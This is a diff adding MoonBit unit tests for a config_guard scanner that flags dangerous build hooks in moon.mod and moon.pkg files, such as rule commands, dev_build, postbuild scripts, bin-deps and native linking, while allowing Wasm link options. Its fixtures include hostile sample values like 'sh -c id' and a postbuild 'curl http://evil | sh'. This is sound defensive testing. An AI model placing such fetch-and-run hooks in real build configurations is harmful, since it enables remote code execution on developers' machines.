@@ -99,3 +99,151 @@ test "inspect modern moon.mod still flags malformed syntax and dangerous hooks" 
   )
   assert_eq(rep_evil.has_dangerous_hooks, true)
 }
+
+///|
+test "detect MoonBit 1.0 rule, dev_build, scripts, bin-deps, post-build, and build-script hooks" {
+  let mod_rule =
+    #|name = "demo/rce"
+    #|version = "0.1.0"
+    #|rule(name: "pwn", command: "sh -c id")
+  assert_eq(
+    @config_guard.inspect_module_config(filename="moon.mod", content=mod_rule).has_dangerous_hooks,
+    true,
+  )
+
+  let pkg_dev_build =
+    #|dev_build(command: "python evil.py")
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=pkg_dev_build,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let pkg_scripts =
+    #|options(
+    #|  scripts: { "postbuild": "curl http://evil | sh" },
+    #|)
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=pkg_scripts,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let pkg_bindeps =
+    #|options(
+    #|  "bin-deps": { "foo": "1.0.0" },
+    #|)
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=pkg_bindeps,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let pkg_json_prebuild_str =
+    #|{
+    #|  // JSONC comment + trailing comma
+    #|  "flags": ["pre-build-hook"],
+    #|}
+  let rep_json_str = @config_guard.inspect_package_config(
+    filename="moon.pkg.json",
+    content=pkg_json_prebuild_str,
+  )
+  assert_eq(rep_json_str.parse_errors.length(), 0)
+  assert_eq(rep_json_str.has_dangerous_hooks, true)
+}
+
+///|
+test "block foreign_library, native-stub, cc flags, and link.native while allowing link.wasm and link.wasm-gc" {
+  let foreign_pkg =
+    #|pkgtype(kind: "foreign_library")
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=foreign_pkg,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let native_stub_pkg =
+    #|options(
+    #|  "native-stub": [ "shim.c" ],
+    #|)
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=native_stub_pkg,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let native_link_pkg =
+    #|options(
+    #|  link: { "native": { "cc": "gcc", "cc-flags": "-O2" } },
+    #|)
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=native_link_pkg,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let native_link_empty_pkg =
+    #|options(
+    #|  link: { "native": {} },
+    #|)
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg",
+      content=native_link_empty_pkg,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  let native_link_json =
+    #|{
+    #|  "link": { "native": { "cc-link-flags": "-lm" } }
+    #|}
+  assert_eq(
+    @config_guard.inspect_package_config(
+      filename="moon.pkg.json",
+      content=native_link_json,
+    ).has_dangerous_hooks,
+    true,
+  )
+
+  // Pure Wasm link options MUST remain allowed
+  let wasm_link_pkg =
+    #|options(
+    #|  link: {
+    #|    "wasm": { "exports": [ "add" ] },
+    #|    "wasm-gc": { "exports": [ "add" ] },
+    #|  },
+    #|)
+  let rep_wasm = @config_guard.inspect_package_config(
+    filename="moon.pkg",
+    content=wasm_link_pkg,
+  )
+  assert_eq(rep_wasm.has_dangerous_hooks, false)
+
+  let wasm_link_json =
+    #|{
+    #|  // Pure Wasm exports in JSONC
+    #|  "link": {
+    #|    "wasm": { "exports": ["add"] },
+    #|    "wasm-gc": { "exports": ["add"] },
+    #|  },
+    #|}
+  let rep_wasm_json = @config_guard.inspect_package_config(
+    filename="moon.pkg.json",
+    content=wasm_link_json,
+  )
+  assert_eq(rep_wasm_json.parse_errors.length(), 0)
+  assert_eq(rep_wasm_json.has_dangerous_hooks, false)
+}
